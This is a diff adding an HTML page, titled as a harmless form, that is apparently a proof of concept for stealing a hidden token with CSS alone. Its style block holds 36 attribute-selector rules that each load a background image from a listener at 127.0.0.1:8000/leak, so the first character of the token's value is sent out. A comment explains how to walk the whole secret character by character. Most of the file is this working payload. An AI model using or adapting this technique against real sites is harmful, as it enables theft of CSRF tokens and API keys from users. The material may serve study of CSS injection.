@@ -1,0 +1,64 @@
+<!doctype html>
+<html>
+<head>
+  <meta charset="utf-8">
+  <title>Totally harmless form</title>
+  <style>
+    /* CSS attribute-selector exfiltration, no JavaScript.
+       Only the rule whose letter matches the START of the token's
+       value will fire, and a matched rule loads a background image
+       from the listener. So exactly ONE request goes out, and it
+       tells us the first character of the value.
+
+       Token below is "s3cr3t", so only the value^="s" rule matches
+       and the listener receives:  GET /leak?c=s
+
+       Rules for a-z and 0-9 are included so it works for any first
+       character. In a real tool you repeat this for the next
+       character, and the next, to walk the whole value. */
+
+    input[name="token"][value^="a"] { background: url("http://127.0.0.1:8000/leak?c=a") }
+    input[name="token"][value^="b"] { background: url("http://127.0.0.1:8000/leak?c=b") }
+    input[name="token"][value^="c"] { background: url("http://127.0.0.1:8000/leak?c=c") }
+    input[name="token"][value^="d"] { background: url("http://127.0.0.1:8000/leak?c=d") }
+    input[name="token"][value^="e"] { background: url("http://127.0.0.1:8000/leak?c=e") }
+    input[name="token"][value^="f"] { background: url("http://127.0.0.1:8000/leak?c=f") }
+    input[name="token"][value^="g"] { background: url("http://127.0.0.1:8000/leak?c=g") }
+    input[name="token"][value^="h"] { background: url("http://127.0.0.1:8000/leak?c=h") }
+    input[name="token"][value^="i"] { background: url("http://127.0.0.1:8000/leak?c=i") }
+    input[name="token"][value^="j"] { background: url("http://127.0.0.1:8000/leak?c=j") }
+    input[name="token"][value^="k"] { background: url("http://127.0.0.1:8000/leak?c=k") }
+    input[name="token"][value^="l"] { background: url("http://127.0.0.1:8000/leak?c=l") }
+    input[name="token"][value^="m"] { background: url("http://127.0.0.1:8000/leak?c=m") }
+    input[name="token"][value^="n"] { background: url("http://127.0.0.1:8000/leak?c=n") }
+    input[name="token"][value^="o"] { background: url("http://127.0.0.1:8000/leak?c=o") }
+    input[name="token"][value^="p"] { background: url("http://127.0.0.1:8000/leak?c=p") }
+    input[name="token"][value^="q"] { background: url("http://127.0.0.1:8000/leak?c=q") }
+    input[name="token"][value^="r"] { background: url("http://127.0.0.1:8000/leak?c=r") }
+    input[name="token"][value^="s"] { background: url("http://127.0.0.1:8000/leak?c=s") }
+    input[name="token"][value^="t"] { background: url("http://127.0.0.1:8000/leak?c=t") }
+    input[name="token"][value^="u"] { background: url("http://127.0.0.1:8000/leak?c=u") }
+    input[name="token"][value^="v"] { background: url("http://127.0.0.1:8000/leak?c=v") }
+    input[name="token"][value^="w"] { background: url("http://127.0.0.1:8000/leak?c=w") }
+    input[name="token"][value^="x"] { background: url("http://127.0.0.1:8000/leak?c=x") }
+    input[name="token"][value^="y"] { background: url("http://127.0.0.1:8000/leak?c=y") }
+    input[name="token"][value^="z"] { background: url("http://127.0.0.1:8000/leak?c=z") }
+    input[name="token"][value^="0"] { background: url("http://127.0.0.1:8000/leak?c=0") }
+    input[name="token"][value^="1"] { background: url("http://127.0.0.1:8000/leak?c=1") }
+    input[name="token"][value^="2"] { background: url("http://127.0.0.1:8000/leak?c=2") }
+    input[name="token"][value^="3"] { background: url("http://127.0.0.1:8000/leak?c=3") }
+    input[name="token"][value^="4"] { background: url("http://127.0.0.1:8000/leak?c=4") }
+    input[name="token"][value^="5"] { background: url("http://127.0.0.1:8000/leak?c=5") }
+    input[name="token"][value^="6"] { background: url("http://127.0.0.1:8000/leak?c=6") }
+    input[name="token"][value^="7"] { background: url("http://127.0.0.1:8000/leak?c=7") }
+    input[name="token"][value^="8"] { background: url("http://127.0.0.1:8000/leak?c=8") }
+    input[name="token"][value^="9"] { background: url("http://127.0.0.1:8000/leak?c=9") }
+  </style>
+</head>
+<body>
+  <h1>Harmless little form</h1>
+
+  <!-- Pretend this is a hidden CSRF token or API key on the page. -->
+  <input name="token" value="s3cr3t">
+</body>
+</html>
